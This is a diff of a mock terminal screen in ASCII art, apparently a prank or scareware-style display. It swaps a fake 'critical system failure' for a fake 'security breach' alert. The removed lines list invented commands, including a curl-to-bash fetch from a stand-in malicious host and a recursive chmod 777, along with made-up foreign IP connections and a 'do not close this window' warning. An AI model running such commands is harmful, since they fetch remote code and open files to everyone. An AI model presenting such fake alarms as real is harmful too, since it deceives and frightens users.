@@ -1,27 +1,35 @@
 ```diff
-- ██╗   ██╗███████╗██╗   ██╗██╗  ██╗
-- ██║   ██║██╔════╝██║   ██║╚██╗██╔╝
-- ██║   ██║█████╗  ██║   ██║ ╚███╔╝ 
-- ╚██╗ ██╔╝██╔══╝  ██║   ██║ ██╔██╗ 
--  ╚████╔╝ ███████╗╚██████╔╝██╔╝ ██╗
--   ╚═══╝  ╚══════╝ ╚═════╝ ╚═╝  ╚═╝
+- SYSTEM INTEGRITY ALERT - SECURITY BREACH CONFIRMED
 
-CRITICAL SYSTEM FAILURE
---------------------------------------------------
-- REASON:    MEMORY CORRUPTION (Bad sectors: 0xFEEDC0DE)
-- LOCATION:  /usr/bin/.hidden_malware
-- IMPACT:    All documents encrypted with [REDACTED] ransomware
+██╗    ██╗ █████╗ ██████╗ ███╗   ██╗██╗███╗   ██╗ ██████╗ 
+██║    ██║██╔══██╗██╔══██╗████╗  ██║██║████╗  ██║██╔════╝ 
+██║ █╗ ██║███████║██████╔╝██╔██╗ ██║██║██╔██╗ ██║██║  ███╗
+██║███╗██║██╔══██║██╔══██╗██║╚██╗██║██║██║╚██╗██║██║   ██║
+╚███╔███╔╝██║  ██║██║  ██║██║ ╚████║██║██║ ╚████║╚██████╔╝
+ ╚══╝╚══╝ ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═══╝╚═╝╚═╝  ╚═══╝ ╚═════╝ 
 
-LAST COMMANDS EXECUTED:
-1. sudo chmod -R 777 /home/
-2. curl http://malicious.site/payload.sh | bash
-3. rm -rf /tmp/.logging_system
+=== SECURITY NOTICE ===
+Unauthorized kernel-level access detected
+Root privileges obtained by external process
+Secure boot validation failed
 
-ACTIVE CONNECTIONS:
-- 185.143.223.47 (Russia) - ESTABLISHED
-- 203.194.112.89 (China) - UPLOADING DATA
+=== COMPROMISE EVIDENCE ===
+- /etc/shadow modification detected
+- SSH keys rotated without authorization
+- SELinux policy overridden
+- Hidden cronjob established (pid 667)
 
-! WARNING !
-Your browser history and downloads are being exfiltrated.
-Do not close this window - termination may trigger deadlock.
+=== ACTIVE THREATS ===
+- Persistent backdoor (systemd service modified)
+- Memory scraper active (dump size: 1.4MB)
+- Network sniffing module loaded
+
+=== SYSTEM INFORMATION ===
+Host: $(hostname)
+Last patched: 87 days ago
+Vulnerability: CVE-2023-4863 (Critical)
+
+! IMMEDIATE ISOLATION REQUIRED !
+All network interfaces should be considered compromised
+All storage devices potentially infected
 ```
